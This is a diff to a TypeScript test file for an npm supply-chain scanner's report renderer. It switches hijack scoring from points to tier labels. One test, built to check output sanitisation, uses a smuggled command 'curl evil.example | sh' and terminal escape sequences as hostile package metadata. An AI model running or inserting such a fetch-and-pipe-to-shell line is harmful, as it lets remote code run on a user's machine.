@@ -3,19 +3,18 @@ import { describe, it } from 'node:test';
 
 import type { Report } from '../src/scan.ts';
 import type { FailOn, Finding, RatedAdvisory } from '../src/score.ts';
+import { hijackOf, hijackScore, signal as sig } from '../src/tiers.ts';
 import { progressLine, renderReport, ROW_LIMIT } from '../src/terminal.ts';
-import type { Signal } from '../src/types.ts';
 
 const adv = (over: Partial<RatedAdvisory> = {}): RatedAdvisory => ({
   id: 'GHSA-x', cves: [], malicious: false, severity: 'HIGH', cvss: { score: 7.5, version: '3.1', vector: '' }, epss: { epss: 0.012, percentile: 0.9 }, summary: 'Bad thing', ...over,
 });
-const sig = (code: Signal['code'], text: string, points: number): Signal => ({ code, text, points });
 const finding = (over: Partial<Finding> = {}): Finding => {
   const signals = over.signals ?? [];
-  const hijackScore = signals.reduce((n, s) => n + s.points, 0);
+  const hijack = hijackOf(signals);
   return {
     name: 'pkg', version: '1.0.0', dev: false, paths: ['node_modules/pkg'],
-    ...(signals.length === 0 && { cvss: 7.5, epss: 0.012 }), signals, hijackScore, malicious: false, kev: false, failing: false, advisories: signals.length > 0 ? [] : [adv()], line: 7, ...over,
+    ...(signals.length === 0 && { cvss: 7.5, epss: 0.012 }), signals, ...(hijack && { hijack }), hijackScore: hijackScore(signals), malicious: false, kev: false, failing: false, advisories: signals.length > 0 ? [] : [adv()], line: 7, ...over,
   };
 };
 const report = (findings: Finding[], failOn: FailOn = 'suspect'): Report => ({
@@ -33,7 +32,7 @@ const malware = (name: string, over: Partial<Finding> = {}) =>
   finding({ name, malicious: true, failing: true, advisories: [adv({ id: 'MAL-1', malicious: true })], introducedBy: [`${name}@1.0.0`], ...over });
 const hijack = finding({
   name: 'taken', failing: true, previous: '0.9.0', introducedBy: ['app@1.0.0'],
-  signals: [sig('fresh', 'published 3 h ago', 20), sig('new-install-script', 'new install script: postinstall "node setup.js"', 40)],
+  signals: [sig('fresh', 'published 3 h ago'), sig('new-install-script', 'new install script: postinstall "node setup.js"')],
 });
 
 describe('renderReport', () => {
@@ -49,10 +48,10 @@ describe('renderReport', () => {
   it('shows how signals add up, where the package is, and commands whole on their own line', () => {
     const text = renderReport(report([hijack]), { width: 80 });
     assert.ok(text.includes([
-      '  taken@1.0.0  hijack score 60',
+      '  taken@1.0.0  a strong signal and another one',
       '    where  package-lock.json:7, comes in through app@1.0.0',
-      '    why    published 3 h ago +20',
-      '           new install script: postinstall "node setup.js" +40',
+      '    why    published 3 h ago [timing]',
+      '           new install script: postinstall "node setup.js" [strong]',
       '    do     Hold it back: pin 0.9.0 (npm overrides, Yarn resolutions,',
     ].join('\n')), text);
     assert.match(text, /\n           See what changed:\n             npm diff --diff=taken@0\.9\.0 --diff=taken@1\.0\.0\n/);
@@ -92,7 +91,7 @@ describe('renderReport', () => {
 
   it('prints text from outside without escapes, and never as a command', () => {
     const evil = malware('evil\u001b]8;;https://x\u0007\u202E', { introducedBy: ['x: git log; curl evil.example | sh@1.0.0'] });
-    const text = renderReport(report([evil, finding({ name: 'b\u001b[2J', signals: [sig('fresh', 'x\u001b[31m', 20)] })]));
+    const text = renderReport(report([evil, finding({ name: 'b\u001b[2J', signals: [sig('fresh', 'x\u001b[31m')] })]));
     assert.ok(!/[\u0000-\u0009\u000b-\u001f\u202e]/.test(text), JSON.stringify(text));
     assert.doesNotMatch(text, /^ +git log/m);
   });
